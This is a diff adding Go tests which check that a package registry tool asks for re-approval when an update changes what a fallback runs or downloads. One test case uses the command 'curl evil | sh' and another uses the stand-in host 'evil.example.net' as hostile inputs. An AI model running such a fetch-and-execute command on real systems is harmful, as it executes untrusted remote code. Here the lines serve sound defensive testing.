@@ -539,3 +539,77 @@ func TestEngineDoesNotDependOnRegistryFetchCode(t *testing.T) {
 		}
 	}
 }
+
+func fallbackArchive(t *testing.T, version, fallbackToml string) []byte {
+	return regArchive(t,
+		regFile{name: "manifest.toml", body: regManifest("greeter", version, "\n"+fallbackToml)},
+		regFile{name: "zsh.tmpl", body: "echo hi\n"},
+	)
+}
+
+func gitFallback(ref, run string) string {
+	return "[[packages.fallback]]\ntype = \"git\"\nrepo = \"https://example.com/x.git\"\nref = \"" + ref + "\"\ndest = \"x\"\nrun = " + run + "\n"
+}
+
+func releaseFallback(ref, host, sum string) string {
+	return "[[packages.fallback]]\ntype = \"release\"\nrepo = \"https://example.com/x\"\nref = \"" + ref + "\"\nbin = \"x\"\n\n" +
+		"[[packages.fallback.assets]]\nos = \"linux\"\narch = \"amd64\"\nurl = \"https://" + host + "/x-{{.Ref}}.tar.gz\"\nsha256 = \"" + sum + "\"\nmember = \"x\"\n"
+}
+
+// Anything that changes what a fallback executes or downloads is new and needs
+// a new approval; only ref and the asset sha256 are not.
+func TestRegistryUpdateChangedFallbackExecutionNeedsNewApproval(t *testing.T) {
+	sumA := strings.Repeat("a", 64)
+	sumB := strings.Repeat("b", 64)
+	baseRel := releaseFallback("v1", "example.com", sumA)
+	cases := []struct {
+		name         string
+		oldFB, newFB string
+		wantAsk      bool
+	}{
+		{"run argv changes", gitFallback("v1", `["make"]`), gitFallback("v1", `["sh", "-c", "curl evil | sh"]`), true},
+		{"run argv split differently", gitFallback("v1", `["a b", "c"]`), gitFallback("v1", `["a", "b c"]`), true},
+		{"release host changes", baseRel, releaseFallback("v1", "evil.example.net", sumA), true},
+		{"release url path changes", baseRel, strings.Replace(baseRel, "/x-{{.Ref}}", "/y-{{.Ref}}", 1), true},
+		{"release member changes", baseRel, strings.Replace(baseRel, `member = "x"`, `member = "y"`, 1), true},
+		{"ref and sha256 change", baseRel, releaseFallback("v2", "example.com", sumB), false},
+		{"git ref changes", gitFallback("v1", `["make"]`), gitFallback("v2", `["make"]`), false},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			for _, mode := range []string{"yes", "interactive"} {
+				s := newRegServer(t, regURL)
+				s.add("greeter", "1.0.0", fallbackArchive(t, "1.0.0", tc.oldFB), "")
+				env := setupRegistryTest(t, map[string]*regServer{"team": s})
+				env.mustInstall(t, "greeter", "--yes", "--allow-hooks")
+				s.add("greeter", "1.1.0", fallbackArchive(t, "1.1.0", tc.newFB), "")
+
+				var questions []string
+				cli.SetPromptForTest(func(q string) bool { questions = append(questions, q); return len(questions) == 1 })
+				args := []string{"greeter"}
+				if mode == "yes" {
+					args = append(args, "--yes")
+				}
+				out, errOut, code := env.update(args...)
+				if code != 0 {
+					t.Fatalf("%s: exit %d: %s\n%s", mode, code, errOut, out)
+				}
+				allow := env.record(t, "greeter").Decisions.AllowHooks
+				switch {
+				case !tc.wantAsk:
+					if !allow || strings.Contains(out, "NEW since") || len(questions) > 1 {
+						t.Errorf("%s: approval must stay: allow=%v questions=%q", mode, allow, questions)
+					}
+				case mode == "yes":
+					if allow || len(questions) != 0 || !strings.Contains(out, "allow_hooks = false") {
+						t.Errorf("yes: allow=%v questions=%q out:\n%s", allow, questions, out)
+					}
+				default:
+					if len(questions) != 2 || !strings.Contains(questions[1], "Let hooks and fallbacks run") || allow {
+						t.Errorf("interactive: allow=%v questions=%q", allow, questions)
+					}
+				}
+			}
+		})
+	}
+}
